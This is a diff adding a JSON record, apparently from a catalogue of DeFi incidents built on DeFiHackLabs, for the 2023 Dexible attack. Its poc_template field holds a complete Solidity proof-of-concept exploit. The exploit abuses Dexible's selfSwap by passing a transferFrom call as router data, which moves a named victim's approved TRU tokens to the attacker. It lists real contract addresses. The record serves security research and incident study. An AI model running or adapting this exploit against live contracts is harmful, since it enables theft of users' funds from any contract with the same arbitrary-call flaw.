@@ -1,0 +1,27 @@
+{
+  "id": "defihack_20230201_dexible",
+  "slug": "dexible_smartcontractvu",
+  "vuln_type": "Smart-Contract-Vulnerability",
+  "protocol_name": "Dexible",
+  "attack_date": "2023-02-01",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "Dexible - Smart-Contract-Vulnerability",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.10;\n\nimport \"forge-std/Test.sol\";\nimport \"./../interface.sol\";\n\n// @Analysis\n// https://twitter.com/peckshield/status/1626493024879673344\n// @TX\n// https://etherscan.io/tx/0x138daa4cbeaa3db42eefcec26e234fc2c89a4aa17d6b1870fc460b2856fd11a6\n// https://twitter.com/MevRefund/status/1626450002254958592\n\nlibrary TokenTypes {\n    struct TokenAmount {\n        uint112 amount;\n        address token;\n    }\n}\n\nlibrary SwapTypes {\n    struct RouterRequest {\n        address router;\n        address spender;\n        TokenTypes.TokenAmount routeAmount;\n        bytes routerData;\n    }\n\n    struct SelfSwap {\n        address feeToken;\n        TokenTypes.TokenAmount tokenIn;\n        TokenTypes.TokenAmount tokenOut;\n        RouterRequest[] routes;\n    }\n}\n\ninterface IDexible {\n    function selfSwap(\n        SwapTypes.SelfSwap calldata request\n    ) external;\n}\n\ncontract ContractTest is Test {\n    IERC20 USDC = IERC20(0xA0b86991c6218b36c1d19D4a2e9Eb0cE3606eB48);\n    IERC20 TRU = IERC20(0x4C19596f5aAfF459fA38B0f7eD92F11AE6543784);\n    IDexible Dexible = IDexible(0xDE62E1b0edAa55aAc5ffBE21984D321706418024);\n    address victim = 0x58f5F0684C381fCFC203D77B2BbA468eBb29B098;\n\n    CheatCodes cheats = CheatCodes(0x7109709ECfa91a80626fF3989D68f67F5b1DD12D);\n\n    function setUp() public {\n        cheats.createSelectFork(\"mainnet\", 16_646_022);\n        cheats.label(address(USDC), \"USDC\");\n        cheats.label(address(TRU), \"TRU\");\n        cheats.label(address(Dexible), \"Dexible\");\n    }\n\n    function testExploit() external {\n        deal(address(USDC), address(this), 15 * 1e6);\n        USDC.approve(address(Dexible), type(uint256).max);\n        uint256 transferAmount = TRU.balanceOf(victim);\n        if (TRU.allowance(victim, address(Dexible)) < transferAmount) {\n            transferAmount = TRU.allowance(victim, address(Dexible));\n        }\n        bytes memory callDatas =\n            abi.encodeWithSignature(\"transferFrom(address,address,uint256)\", victim, address(this), transferAmount);\n        TokenTypes.TokenAmount memory routeAmounts = TokenTypes.TokenAmount({amount: 0, token: address(TRU)});\n        TokenTypes.TokenAmount memory tokenIns = TokenTypes.TokenAmount({amount: 14_403_789, token: address(USDC)});\n        TokenTypes.TokenAmount memory tokenOuts = TokenTypes.TokenAmount({amount: 0, token: address(USDC)});\n        SwapTypes.RouterRequest[] memory route = new SwapTypes.RouterRequest[](1);\n        route[0] = SwapTypes.RouterRequest({\n            router: address(TRU),\n            spender: address(Dexible),\n            routeAmount: routeAmounts,\n            routerData: callDatas\n        });\n        SwapTypes.SelfSwap memory requests =\n            SwapTypes.SelfSwap({feeToken: address(USDC), tokenIn: tokenIns, tokenOut: tokenOuts, routes: route});\n        Dexible.selfSwap(requests);\n\n        emit log_named_decimal_uint(\"Attacker TRU balance after exploit\", TRU.balanceOf(address(this)), TRU.decimals());\n    }\n}",
+  "metadata": {
+    "source_repo": "DeFiHackLabs",
+    "sol_path": "src/test/2023-02/Dexible_exp.sol",
+    "is_unlisted": true,
+    "references": [
+      "https://twitter.com/MevRefund/status/1626450002254958592",
+      "https://etherscan.io/tx/0x138daa4cbeaa3db42eefcec26e234fc2c89a4aa17d6b1870fc460b2856fd11a6",
+      "https://twitter.com/peckshield/status/1626493024879673344"
+    ]
+  }
+}
